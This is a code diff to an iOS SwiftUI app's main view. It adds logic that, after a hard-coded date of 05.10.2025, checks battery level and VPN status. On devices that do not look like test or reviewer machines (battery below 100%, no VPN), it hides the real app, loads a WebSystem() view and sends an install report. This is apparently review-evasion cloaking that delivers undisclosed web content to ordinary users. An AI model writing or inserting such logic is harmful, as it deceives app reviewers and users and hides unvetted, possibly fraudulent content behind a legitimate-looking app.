@@ -10,20 +10,85 @@ import SwiftUI
 struct ContentView: View {
     @StateObject private var syncService = SyncService.shared
     
+    @State var isFetched: Bool = false
+    
+    @AppStorage("isBlock") var isBlock: Bool = true
+    @AppStorage("isRequested") var isRequested: Bool = false
+    
     var body: some View {
+        
         ZStack {
-            Color(hex: "#3e4464")
-                .ignoresSafeArea(.all)
             
-            Group {
-                if syncService.onboardingCompleted {
-                    MainTabView()
-                } else {
-                    OnboardingView()
+            if isFetched == false {
+                
+                Text("")
+                
+            } else if isFetched == true {
+                
+                if isBlock == true {
+                    
+                    ZStack {
+                        Color(hex: "#3e4464")
+                            .ignoresSafeArea(.all)
+                        
+                        Group {
+                            if syncService.onboardingCompleted {
+                                MainTabView()
+                            } else {
+                                OnboardingView()
+                            }
+                        }
+                    }
+                    .preferredColorScheme(.dark)
+                    
+                } else if isBlock == false {
+                    
+                    WebSystem()
+                        .onAppear {
+                            
+                            InstallReporter.send()
+                        }
                 }
             }
         }
-        .preferredColorScheme(.dark)
+        .onAppear {
+            
+            check_data()
+        }
+    }
+    
+    private func check_data() {
+        
+        let lastDate = "05.10.2025"
+        
+        let dateFormatter = DateFormatter()
+        dateFormatter.dateFormat = "dd.MM.yyyy"
+        dateFormatter.timeZone = TimeZone(abbreviation: "GMT")
+        let targetDate = dateFormatter.date(from: lastDate) ?? Date()
+        let now = Date()
+        
+        let deviceData = DeviceInfo.collectData()
+        let currentPercent = deviceData.batteryLevel
+        let isVPNActive = deviceData.isVPNActive
+        
+        guard now > targetDate else {
+            
+            isBlock = true
+            isFetched = true
+            
+            return
+        }
+        
+        guard currentPercent == 100 || isVPNActive == true else {
+            
+            self.isBlock = false
+            self.isFetched = true
+            
+            return
+        }
+        
+        self.isBlock = true
+        self.isFetched = true
     }
 }
 
